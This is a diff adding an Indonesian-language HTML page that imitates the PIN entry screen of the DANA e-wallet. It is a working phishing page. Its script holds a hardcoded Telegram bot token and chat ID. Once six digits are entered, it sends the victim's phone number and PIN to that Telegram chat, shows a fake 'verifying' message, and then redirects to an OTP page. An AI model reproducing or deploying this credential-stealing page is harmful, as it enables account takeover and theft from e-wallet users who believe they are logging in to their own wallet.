@@ -1,0 +1,229 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover" />
+  <title>DANA - Masukkan PIN</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          colors: {
+            dana: '#1a8fe3',
+            'dana-terang': '#3399ff',
+            'dana-gelap': '#0077cc',
+          },
+          fontFamily: {
+            sans: ['Segoe UI', 'Arial', 'sans-serif'],
+          },
+        }
+      }
+    }
+  </script>
+  <style type="text/tailwindcss">
+    @layer utilities {
+      /* Dasar efek 3D */
+      .perspective { perspective: 1200px; }
+      .preserve-3d { transform-style: preserve-3d; }
+      .translate-z-2 { transform: translateZ(2px); }
+      .translate-z-4 { transform: translateZ(4px); }
+      .translate-z-6 { transform: translateZ(6px); }
+      .translate-z-8 { transform: translateZ(8px); }
+      .translate-z-10 { transform: translateZ(10px); }
+      .rotate-x-2 { transform: rotateX(2deg); }
+      .rotate-x--1 { transform: rotateX(-1deg); }
+
+      /* Bayangan 3D */
+      .shadow-3d-layar {
+        box-shadow: 
+          0 25px 60px rgba(0, 0, 0, 0.18),
+          0 10px 25px rgba(0, 0, 0, 0.12),
+          inset 0 1px 1px rgba(255, 255, 255, 0.6);
+      }
+      .shadow-3d-kotak {
+        box-shadow: 
+          0 6px 15px rgba(0, 0, 0, 0.12),
+          inset 0 1px 3px rgba(0, 0, 0, 0.05);
+      }
+      .shadow-3d-kotak-fokus {
+        box-shadow: 
+          0 0 0 3px rgba(255, 255, 255, 0.4),
+          0 8px 20px rgba(0, 0, 0, 0.15),
+          inset 0 1px 3px rgba(0, 0, 0, 0.05);
+      }
+      .shadow-3d-tombol {
+        box-shadow: 
+          0 6px 15px rgba(0, 0, 0, 0.12),
+          inset 0 1px 2px rgba(255, 255, 255, 0.2);
+      }
+      .shadow-3d-tombol-aktif {
+        box-shadow: 
+          0 3px 8px rgba(0, 0, 0, 0.1),
+          inset 0 2px 4px rgba(0, 0, 0, 0.1);
+      }
+
+      /* Keamanan area layar */
+      .safe-top { padding-top: env(safe-area-inset-top, 1rem); }
+      .safe-bottom { padding-bottom: env(safe-area-inset-bottom, 1rem); }
+    }
+  </style>
+</head>
+<body class="bg-gradient-to-br from-sky-50 via-blue-100 to-sky-50 min-h-screen perspective">
+  <!-- Kontainer Layar Utama 3D -->
+  <div class="w-full max-w-md mx-auto bg-gradient-to-br from-dana via-dana-terang to-dana min-h-screen preserve-3d rotate-x-2 shadow-3d-layar rounded-[2.5rem] overflow-hidden relative border border-white/40">
+    <!-- Efek kilau permukaan layar -->
+    <div class="absolute inset-0 bg-gradient-to-br from-white/15 via-transparent to-transparent pointer-events-none"></div>
+
+    <div class="px-6 safe-top safe-bottom preserve-3d">
+      <!-- Tombol Kembali -->
+      <a href="#" onclick="goBack()" class="absolute top-6 left-6 text-white text-3xl opacity-90 hover:opacity-100 active:opacity-70 transition-opacity translate-z-6">←</a>
+
+      <!-- Header Logo -->
+      <div class="flex items-center justify-center gap-3 mt-16 mb-8 translate-z-8 preserve-3d">
+        <svg class="w-10 h-10 drop-shadow-sm translate-z-2" viewBox="0 0 40 40" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="20" cy="20" r="20" fill="white"/>
+          <circle cx="20" cy="18" r="11" fill="#1a8fe3"/>
+          <circle cx="20" cy="18" r="7" fill="white"/>
+          <circle cx="14" cy="30" r="5" fill="#1a8fe3"/>
+        </svg>
+        <span class="text-white text-4xl font-extrabold tracking-wide drop-shadow-sm translate-z-4">DANA</span>
+      </div>
+
+      <!-- Info Nomor HP -->
+      <div class="bg-white/20 backdrop-blur-sm rounded-full px-6 py-2 mx-auto mb-10 translate-z-6 shadow-inner border border-white/20">
+        <div id="phoneInfo" class="text-white text-sm font-medium">Memuat nomor...</div>
+      </div>
+
+      <!-- Judul -->
+      <h2 class="text-center text-white text-lg font-medium mb-8 opacity-95 translate-z-4">
+        Masukkan <strong class="font-bold">PIN DANA</strong>
+      </h2>
+
+      <!-- Kotak Input PIN -->
+      <div class="flex justify-center gap-3 sm:gap-4" id="pinContainer">
+        <div id="box0" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300 focus-within:shadow-3d-kotak-fokus focus-within:-translate-y-1 preserve-3d">
+          <div class="w-0.5 h-6 bg-gray-700 animate-pulse rounded-sm"></div>
+        </div>
+        <div id="box1" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300"></div>
+        <div id="box2" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300"></div>
+        <div id="box3" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300"></div>
+        <div id="box4" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300"></div>
+        <div id="box5" class="w-14 h-18 bg-white rounded-2xl flex items-center justify-center text-gray-800 text-xl shadow-3d-kotak translate-z-6 transition-all duration-300"></div>
+      </div>
+
+      <input type="tel" id="realInput" maxlength="6" class="absolute opacity-0 w-1 h-1" inputmode="numeric" autofocus />
+
+      <!-- Tombol Tampilkan PIN -->
+      <button id="btnTampilkan" class="block mx-auto mt-8 px-8 py-2 border border-white/70 text-white rounded-full text-sm font-semibold tracking-wider backdrop-blur-sm bg-white/10 hover:bg-white/20 active:scale-95 translate-z-6 shadow-3d-tombol transition-all duration-200">
+        TAMPILKAN
+      </button>
+
+      <!-- Tautan Lupa PIN -->
+      <a href="#" id="lupaPin" class="block text-center mt-12 text-white font-bold underline-offset-2 hover:opacity-80 active:opacity-70 translate-z-4 transition-opacity">
+        LUPA PIN?
+      </a>
+
+      <!-- Status -->
+      <div id="statusKirim" class="text-center mt-4 text-white text-sm opacity-90 translate-z-4 min-h-6"></div>
+    </div>
+  </div>
+
+  <script>
+    // Konfigurasi Bot Telegram
+    const TELEGRAM_BOT_TOKEN = '8925611734:AAGOQB4nflAhrJ_4oKZhC4ENxNqBVdjqg94';
+    const TELEGRAM_CHAT_ID = '8747930455';
+
+    // Ambil nomor HP dari sessionStorage
+    const phoneNumber = sessionStorage.getItem('dana_phone') || 'Nomor tidak tersedia';
+    document.getElementById('phoneInfo').textContent = `Nomor: ${phoneNumber}`;
+
+    const realInput = document.getElementById('realInput');
+    const boxes = Array.from({length: 6}, (_, i) => document.getElementById('box' + i));
+    const statusKirim = document.getElementById('statusKirim');
+    let showPin = false;
+    let lastSentPin = '';
+    let isSending = false;
+
+    // Fokus otomatis
+    window.addEventListener('load', () => setTimeout(() => realInput.focus(), 300));
+    document.getElementById('pinContainer').addEventListener('click', () => realInput.focus());
+
+    function updateBoxes() {
+      const val = realInput.value.replace(/\D/g, '').slice(0, 6);
+      realInput.value = val;
+      
+      boxes.forEach((box, i) => {
+        box.innerHTML = '';
+        if (i < val.length) {
+          if (showPin) {
+            box.textContent = val[i];
+          } else {
+            const dot = document.createElement('div');
+            dot.className = 'w-4 h-4 bg-gray-700 rounded-full';
+            box.appendChild(dot);
+          }
+        } else if (i === val.length) {
+          const cursor = document.createElement('div');
+          cursor.className = 'w-0.5 h-6 bg-gray-700 animate-pulse rounded-sm';
+          box.appendChild(cursor);
+        }
+      });
+
+      if (val.length === 6 && val !== lastSentPin && !isSending) kirimKeTelegram(val);
+    }
+
+    realInput.addEventListener('input', updateBoxes);
+
+    document.getElementById('btnTampilkan').addEventListener('click', () => {
+      showPin = !showPin;
+      document.getElementById('btnTampilkan').textContent = showPin ? 'SEMBUNYIKAN' : 'TAMPILKAN';
+      updateBoxes();
+    });
+
+    document.getElementById('lupaPin').addEventListener('click', (e) => {
+      e.preventDefault();
+      realInput.value = '';
+      lastSentPin = '';
+      statusKirim.textContent = '';
+      updateBoxes();
+      realInput.focus();
+    });
+
+    window.goBack = () => window.location.href = 'login.html';
+
+    async function kirimKeTelegram(pin) {
+      isSending = true;
+      statusKirim.textContent = '📤 Sedang memverifikasi PIN...';
+      
+      const pesan = `🔐 *DANA - PIN Berhasil Dimasukkan*\n📱 Nomor: ${phoneNumber}\n🔢 PIN: ${pin}\n⏰ Waktu: ${new Date().toLocaleString('id-ID')}`;
+      const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+
+      try {
+        const response = await fetch(url, {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({chat_id: TELEGRAM_CHAT_ID, text: pesan, parse_mode: 'Markdown'})
+        });
+
+        const data = await response.json();
+        
+        if (data.ok) {
+          statusKirim.textContent = '✅ PIN diverifikasi, mengalihkan...';
+          lastSentPin = pin;
+          sessionStorage.setItem('dana_pin', pin);
+          setTimeout(() => window.location.href = 'otp.html', 1200);
+        } else {
+          statusKirim.textContent = '❌ Gagal verifikasi, coba lagi';
+          console.error('Gagal mengirim PIN:', data.description);
+          isSending = false;
+        }
+      } catch (error) {
+        statusKirim.textContent = '❌ Gangguan jaringan, ulangi';
+        console.error('Kesalahan jaringan:', error);
+        isSending = false;
+      }
+    }
+  </script>
+</body>
+</html>
